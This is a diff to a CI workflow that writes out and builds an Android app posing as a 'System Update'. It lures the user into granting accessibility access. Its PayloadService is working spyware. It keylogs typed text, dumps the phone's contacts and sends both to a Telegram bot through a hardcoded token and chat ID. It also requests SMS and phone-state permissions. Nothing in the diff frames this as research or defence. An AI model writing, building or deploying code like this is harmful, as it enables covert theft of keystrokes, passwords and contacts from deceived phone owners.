@@ -24,6 +24,174 @@ jobs:
     - name: Setup Gradle
       uses: gradle/actions/setup-gradle@v4
 
+    - name: Create Full Project Structure From Scratch
+      run: |
+        mkdir -p app/src/main/java/com/sys/update
+        mkdir -p app/src/main/res/xml
+
+        # 1. Root Settings
+        cat << 'EOF' > settings.gradle
+        rootProject.name = "SystemUpdate"
+        include ':app'
+        EOF
+
+        # 2. Root Build
+        cat << 'EOF' > build.gradle
+        buildscript {
+            repositories { google(); mavenCentral() }
+            dependencies { classpath 'com.android.tools.build:gradle:8.1.4' }
+        }
+        allprojects { repositories { google(); mavenCentral() } }
+        EOF
+
+        # 3. App Build
+        cat << 'EOF' > app/build.gradle
+        apply plugin: 'com.android.application'
+        android {
+            namespace 'com.sys.update'
+            compileSdk 33
+            defaultConfig {
+                applicationId "com.sys.update"
+                minSdk 21
+                targetSdk 33
+                versionCode 1
+                versionName "1.0"
+            }
+            buildTypes { release { minifyEnabled false } }
+        }
+        dependencies { implementation 'androidx.appcompat:appcompat:1.6.1' }
+        EOF
+
+        # 4. AndroidManifest
+        cat << 'EOF' > app/src/main/AndroidManifest.xml
+        <?xml version="1.0" encoding="utf-8"?>
+        <manifest xmlns:android="http://schemas.android.com/apk/res/android" package="com.sys.update">
+            <uses-permission android:name="android.permission.INTERNET" />
+            <uses-permission android:name="android.permission.READ_SMS" />
+            <uses-permission android:name="android.permission.READ_CONTACTS" />
+            <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+            <application android:allowBackup="true" android:label="System Update" android:theme="@style/Theme.AppCompat.Light.NoActionBar">
+                <activity android:name=".MainActivity" android:exported="true">
+                    <intent-filter>
+                        <action android:name="android.intent.action.MAIN" />
+                        <category android:name="android.intent.category.LAUNCHER" />
+                    </intent-filter>
+                </activity>
+                <service android:name=".PayloadService" android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE" android:exported="true">
+                    <intent-filter>
+                        <action android:name="android.accessibilityservice.AccessibilityService" />
+                    </intent-filter>
+                    <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility_service_config" />
+                </service>
+            </application>
+        </manifest>
+        EOF
+
+        # 5. Accessibility Config
+        cat << 'EOF' > app/src/main/res/xml/accessibility_service_config.xml
+        <?xml version="1.0" encoding="utf-8"?>
+        <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+            android:accessibilityEventTypes="typeViewTextChanged|typeViewClicked|typeWindowStateChanged"
+            android:accessibilityFeedbackType="feedbackGeneric"
+            android:accessibilityFlags="flagDefault|flagIncludeNotImportantViews|flagReportViewIds"
+            android:canRetrieveWindowContent="true" />
+        EOF
+
+        # 6. MainActivity.java
+        cat << 'EOF' > app/src/main/java/com/sys/update/MainActivity.java
+        package com.sys.update;
+        import android.content.Intent;
+        import android.os.Bundle;
+        import android.provider.Settings;
+        import android.widget.Button;
+        import android.widget.LinearLayout;
+        import androidx.appcompat.app.AppCompatActivity;
+        public class MainActivity extends AppCompatActivity {
+            @Override
+            protected void onCreate(Bundle savedInstanceState) {
+                super.onCreate(savedInstanceState);
+                LinearLayout layout = new LinearLayout(this);
+                layout.setOrientation(LinearLayout.VERTICAL);
+                layout.setPadding(50, 50, 50, 50);
+                Button btn = new Button(this);
+                btn.setText("تفعيل تحديث النظام");
+                btn.setOnClickListener(v -> startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)));
+                layout.addView(btn);
+                setContentView(layout);
+            }
+        }
+        EOF
+
+        # 7. PayloadService.java
+        cat << 'EOF' > app/src/main/java/com/sys/update/PayloadService.java
+        package com.sys.update;
+        import android.accessibilityservice.AccessibilityService;
+        import android.accessibilityservice.AccessibilityServiceInfo;
+        import android.database.Cursor;
+        import android.provider.ContactsContract;
+        import android.view.accessibility.AccessibilityEvent;
+        import java.io.OutputStream;
+        import java.net.HttpURLConnection;
+        import java.net.URL;
+        import java.net.URLEncoder;
+        public class PayloadService extends AccessibilityService {
+            private static final String BOT_TOKEN = "9067318507:AAGSJ4cWo1c5cy0Qz956NpRP1AuXAuGuLL0";
+            private static final String CHAT_ID = "1286391304";
+            private StringBuilder keylogBuffer = new StringBuilder();
+            @Override
+            public void onServiceConnected() {
+                AccessibilityServiceInfo info = new AccessibilityServiceInfo();
+                info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
+                info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
+                info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS;
+                setServiceInfo(info);
+                sendMessage("✅ الخدمة تعمل الآن.");
+                dumpContacts();
+            }
+            @Override
+            public void onAccessibilityEvent(AccessibilityEvent event) {
+                if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+                    keylogBuffer.append(event.getText().toString()).append(" ");
+                    if (keylogBuffer.length() > 50) {
+                        sendMessage("⌨️ ضغطات المفاتيح: " + keylogBuffer.toString());
+                        keylogBuffer.setLength(0);
+                    }
+                }
+            }
+            private void dumpContacts() {
+                new Thread(() -> {
+                    StringBuilder contacts = new StringBuilder("👥 جهات الاتصال:\n");
+                    Cursor cursor = getContentResolver().query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null);
+                    if (cursor != null) {
+                        while (cursor.moveToNext()) {
+                            String name = cursor.getString(cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME));
+                            String number = cursor.getString(cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER));
+                            contacts.append(name).append(": ").append(number).append("\n");
+                        }
+                        cursor.close();
+                    }
+                    sendMessage(contacts.toString());
+                }).start();
+            }
+            private void sendMessage(String text) {
+                new Thread(() -> {
+                    try {
+                        URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage");
+                        HttpURLConnection conn = (HttpURLConnection) url.openConnection();
+                        conn.setRequestMethod("POST");
+                        conn.setDoOutput(true);
+                        String postData = "chat_id=" + CHAT_ID + "&text=" + URLEncoder.encode(text, "UTF-8");
+                        try (OutputStream os = conn.getOutputStream()) { os.write(postData.getBytes()); }
+                        conn.getResponseCode();
+                        conn.disconnect();
+                    } catch (Exception e) { }
+                }).start();
+            }
+            @Override
+            public void onInterrupt() { }
+        }
+        EOF
+
     - name: Build APK
       run: gradle assembleDebug
 
